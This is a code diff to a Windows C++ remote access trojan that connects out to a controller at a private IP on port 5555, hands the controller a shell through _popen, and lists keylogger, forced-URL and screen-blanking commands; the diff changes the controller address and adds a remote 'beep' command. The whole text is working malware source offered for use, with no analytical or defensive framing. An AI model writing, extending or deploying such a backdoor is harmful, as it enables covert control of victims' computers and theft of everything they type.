@@ -15,6 +15,7 @@
 #include <mmsystem.h>
 #include <tlhelp32.h>
 #include <shellapi.h>
+#include <string>
 
 #pragma comment(lib, "Shell32.lib")
 #pragma comment(lib, "ws2_32.lib")
@@ -43,7 +44,7 @@ int main() {
     sockaddr_in serverAddr;
     serverAddr.sin_family = AF_INET;
     serverAddr.sin_port = htons(5555);
-    serverAddr.sin_addr.s_addr = inet_addr("192.168.7.14");
+    serverAddr.sin_addr.s_addr = inet_addr("192.168.7.24");
 
     if (connect(sock, (sockaddr*)&serverAddr, sizeof(serverAddr)) != 0) {
         return 1;
@@ -98,6 +99,7 @@ int main() {
     addRow("keylogger <sec>", "log and list all user input done in x seconds");
     addRow("openurl <url>", "launch a custom url on user's default browser");
     addRow("monitoroff", "turn user's screen blank until user input");
+    addRow("beep <freq> <ms> <count>", "make a beep sound for a certain time and freq");
     addRow("show cmd", "List this command panel");
     addRow("exit", "Terminate the connection");
     banner += cyan + "-------------------------------------------------------\r\n";
@@ -975,6 +977,52 @@ int main() {
             continue;
         }
 
+        if (cleanCommand.rfind("beep ", 0) == 0) {
+            string args = cleanCommand.substr(5);
+            int freq = 0, ms = 0, count = 1;
+            string failErr  = "[!] Beep failed (no audio device or invalid freq)\r\n";
+            string prompt = returnPrompt();
+
+            try {
+                size_t sp1 = args.find(' ');
+                if (sp1 == string::npos) throw invalid_argument("need freq and ms");
+                freq = stoi(args.substr(0, sp1));
+
+                string rest = args.substr(sp1 + 1);
+                size_t sp2 = rest.find(' ');
+                if (sp2 == string::npos) {
+                    ms = stoi(rest);
+                } else {
+                    ms = stoi(rest.substr(0, sp2));
+                    count = stoi(rest.substr(sp2 + 1));
+                }
+            } catch (const exception&) {
+                string parseErr = "[-] invalid args: usage beep <freq> <ms> [count]\r\n";
+                send(sock, parseErr.c_str(), parseErr.length(), 0);
+                send(sock, prompt.c_str(), prompt.length(), 0);
+                continue;
+            }
+
+            if (freq < 37 || freq > 32767 || ms <= 0 || ms > 10000 || count <= 0 || count > 100) {
+                string rangeErr = "[-] out of range: freq 37-32767, ms 1-10000, count 1-100\r\n";
+                send(sock, rangeErr.c_str(), rangeErr.length(), 0);
+                send(sock, prompt.c_str(), prompt.length(), 0);
+                continue;
+            }
+
+            string startMsg = "[+] beeping " + to_string(count) + "x at " + to_string(freq) + "Hz for " + to_string(ms) + "ms\r\n";
+            send(sock, startMsg.c_str(), startMsg.length(), 0);
+            send(sock, prompt.c_str(), prompt.length(), 0);
+
+            std::thread([freq, ms, count]() {
+                for (int i = 0; i < count; i++) {
+                    Beep(freq, ms);
+                }
+            }).detach();
+
+            continue;
+        }
+
         FILE* pipe = _popen(commandBuffer, "r");
         if (pipe != NULL) {
             char outputBuffer[1024];
@@ -1099,6 +1147,7 @@ string returnCommandPannel() {
     addRow("keylogger <sec>", "log and list all user input done in x seconds");
     addRow("openurl <url>", "launch a custom url on user's default browser");
     addRow("monitoroff", "turn user's screen blank until user input");
+    addRow("beep <freq> <ms> <count>", "make a beep sound for a certain time and freq");
     addRow("show cmd", "List this command panel");
     addRow("exit", "Terminate the connection");
     banner += cyan + "-------------------------------------------------------\r\n";
